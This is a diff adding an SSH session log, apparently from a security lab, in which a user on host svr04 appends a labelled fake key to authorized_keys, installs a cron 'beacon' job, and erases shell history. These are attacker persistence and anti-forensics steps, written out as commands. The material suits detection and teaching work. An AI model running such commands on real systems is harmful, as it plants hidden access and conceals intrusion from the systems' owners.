@@ -1,0 +1,20 @@
+Warning: Permanently added '[192.168.239.20]:2222' (ED25519) to the list of known hosts.
+labuser@192.168.239.20's password: 
+
+The programs included with the Debian GNU/Linux system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Debian GNU/Linux comes with ABSOLUTELY NO WARRANTY, to the extent
+permitted by applicable law.
+[4hlabuser@svr04:~$ mkdir -p .ssh
+[4l[4hlabuser@svr04:~$ echo 'ssh-ed25519 AAAA-LAB-FAKE-KEY-KHONG-PHAI-KHOA-THAT lab-attacker@nt140' >> .ssh/authorized_keys
+[4l[4hlabuser@svr04:~$ cat .ssh/authorized_keys
+[4lssh-ed25519 AAAA-LAB-FAKE-KEY-KHONG-PHAI-KHOA-THAT lab-attacker@nt140
+[4hlabuser@svr04:~$ echo '*/5 * * * * /tmp/.lab_fake_beacon.sh # lab-gia' | crontab -
+[4l[4llabuser@svr04:~$ crontab -l
+[4lno crontab for labuser
+[4hlabuser@svr04:~$ history -c
+[4l[4hlabuser@svr04:~$ rm -f .bash_history
+[4l[4hlabuser@svr04:~$ exit
+[4lConnection to 192.168.239.20 closed.
